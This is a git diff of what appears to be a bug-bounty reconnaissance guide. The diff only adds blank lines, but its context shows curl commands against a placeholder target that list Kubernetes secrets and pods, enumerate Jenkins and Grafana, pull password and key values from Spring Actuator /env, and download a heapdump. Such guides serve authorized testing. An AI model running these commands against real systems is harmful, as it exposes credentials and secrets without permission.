@@ -48,6 +48,7 @@ When given a root domain:
 Exposed infrastructure appeared 5 times in the top 100 reports.
 
 **Exposed CI/CD:**
+
 ```bash
 # Jenkins — often no auth required
 curl -s "https://jenkins.target.com/api/json" | jq '.jobs[].name'
@@ -60,6 +61,7 @@ done
 ```
 
 **Exposed Grafana:**
+
 ```bash
 curl -s "https://grafana.target.com/api/search" | jq '.[].title'
 curl -s "https://grafana.target.com/api/dashboards/db/home" | jq '.dashboard.panels[].targets'
@@ -67,6 +69,7 @@ curl -s "https://grafana.target.com/api/dashboards/db/home" | jq '.dashboard.pan
 ```
 
 **Exposed Kubernetes API:**
+
 ```bash
 curl -sk "https://target.com:6443/api/v1/namespaces"
 curl -sk "https://target.com:6443/api/v1/pods"
@@ -75,6 +78,7 @@ curl -sk "https://target.com:6443/api/v1/secrets"
 ```
 
 **Exposed Spring Actuators:**
+
 ```bash
 curl -s "https://target.com/actuator/env" | jq '.propertySources[].properties | to_entries[] | select(.key | test("password|secret|key"))'
 curl -s "https://target.com/actuator/heapdump" -o heapdump
